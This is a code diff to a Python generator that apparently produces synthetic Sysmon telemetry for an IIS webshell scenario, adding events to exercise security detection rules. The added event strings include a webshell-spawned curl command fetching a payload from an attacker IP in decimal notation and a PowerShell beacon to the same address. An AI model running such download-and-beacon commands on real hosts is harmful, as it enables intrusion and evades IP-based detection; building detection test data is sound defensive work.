@@ -96,6 +96,7 @@ class NemesIISCycle:
             self.mac = "02:42:18:c5:21:58"
             self.gcp_instance_id = "77102938475610"
             self.attacker_ip = "198.51.100.211"
+            self.attacker_ip_dec = "3325256915"
         else:
             self.host = "CYM-FIN-WEB02"
             self.fqdn = "cym-fin-web02.c.cymbal-fintech-ai.internal"
@@ -104,6 +105,7 @@ class NemesIISCycle:
             self.mac = "02:42:58:f0:80:86"
             self.gcp_instance_id = "77102938475611"
             self.attacker_ip = "198.51.100.212"
+            self.attacker_ip_dec = "3325256916"
 
         self.app_user = f"{self.host}\\svc-fintech-web"
         self.w3wp_guid = "{" + str(uuid.UUID(det(f"{self.salt}:w3wp", 32))) + "}"
@@ -315,6 +317,33 @@ class NemesIISCycle:
             self.w3wp_guid,
             "nemesiis_vbc",
         )
+        # Triggers curated rule ur_CC945D23-5BA5-4F0F-9F33-BA86DAA110DA (Webserver Process Potential Webshell Execution)
+        cmd_pid = 4418 + self.idx
+        cmd_path = "C:\\Windows\\System32\\cmd.exe"
+        cmd_line = f'"C:\\Windows\\System32\\cmd.exe" /c curl.exe -s -o C:\\ProgramData\\svc_update.dat http://{self.attacker_ip_dec}/stage/update.dat'
+        cmd_guid = self.sysmon_proc(
+            self.at(2, 56),
+            cmd_path,
+            cmd_line,
+            cmd_pid,
+            w3wp_img,
+            w3wp_cmd,
+            self.w3wp_pid,
+            self.w3wp_guid,
+            "nemesiis_cmd_webshell",
+        )
+        # Triggers curated rule ur_2df5dda7-1470-40ce-bc8f-245d3d133512 (Shell Spawning Curl Request to Decimal IPv4 Address)
+        self.sysmon_proc(
+            self.at(2, 58),
+            "C:\\Windows\\System32\\curl.exe",
+            f'curl.exe -s -o C:\\ProgramData\\svc_update.dat http://{self.attacker_ip_dec}/stage/update.dat',
+            4420 + self.idx,
+            cmd_path,
+            cmd_line,
+            cmd_pid,
+            cmd_guid,
+            "nemesiis_curl_dec_ip",
+        )
         # Triggers curated rule ur_ddff753a-1253-4a4d-9532-a05abe6f44f6 (Web Server Process Launching Whoami)
         self.sysmon_proc(
             self.at(3, 4),
@@ -326,6 +355,18 @@ class NemesIISCycle:
             self.w3wp_pid,
             self.w3wp_guid,
             "nemesiis_whoami",
+        )
+        # Triggers curated rule ur_d9142a83-6b7c-4e2f-9a18-3c56f1b724e9 (PowerShell Web Request to Abbreviated Integer IPv4 Address)
+        self.sysmon_proc(
+            self.at(3, 15),
+            "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+            f'"powershell.exe" -NoProfile -NonInteractive -Command "Invoke-WebRequest -Uri http://{self.attacker_ip_dec}/beacon/checkin"',
+            4429 + self.idx,
+            w3wp_img,
+            w3wp_cmd,
+            self.w3wp_pid,
+            self.w3wp_guid,
+            "nemesiis_ps_dec_ip",
         )
         # Triggers curated rule ur_535d19ac-44b2-4a72-9d20-a37131c4df53 (W3wp Exe Launching Invoke Webrequest)
         ps_pid = 4435 + self.idx
@@ -451,6 +492,9 @@ class NemesIISCycle:
             "event_counts": counts,
             "rules": sorted(rules.keys()),
             "curated_rules_exercised": [
+                "ur_CC945D23-5BA5-4F0F-9F33-BA86DAA110DA",
+                "ur_2df5dda7-1470-40ce-bc8f-245d3d133512",
+                "ur_d9142a83-6b7c-4e2f-9a18-3c56f1b724e9",
                 "ur_ddff753a-1253-4a4d-9532-a05abe6f44f6",
                 "ur_535d19ac-44b2-4a72-9d20-a37131c4df53",
             ],
